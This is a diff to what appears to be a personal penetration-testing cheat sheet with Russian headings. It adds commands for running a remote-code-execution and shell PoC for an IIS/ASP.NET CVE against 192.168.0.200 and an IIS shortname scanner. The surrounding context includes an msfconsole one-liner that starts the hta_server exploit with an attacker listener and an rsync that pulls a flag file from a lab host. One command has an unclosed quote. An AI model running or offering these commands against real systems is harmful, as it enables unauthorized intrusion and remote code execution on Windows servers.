@@ -2139,6 +2139,19 @@ rsync 10.129.228.37::public/flag.txt flag.txt
 	t.remove(unicode('dc02.lab02.local'))
 	EOF
 
+
+# CVE-2026-142748 (NemesIIS) PoC (ASP.NET)
+	https://github.com/dinosn/CVE-2026-142748
+	
+	python3 poc_rce.py --target https://192.168.0.200 --insecure --cmd 'whoami /all
+  
+  	python3 poc_shell.py --target https://192.168.0.200/certsrv/ --insecure
+	проверка
+	
+	cd /home/max/Exploit/windows_DC/IIS_shortname_Scanner
+	./iis_shortname_scan.py http://192.168.0.200
+	
+	
 # Произвольное выполнение файла
 
 	msfconsole -x "use exploit/windows/misc/hta_server; set LHOST 10.10.14.207; set LPORT 8443; set SRVHOST 10.10.14.207; run -j" 
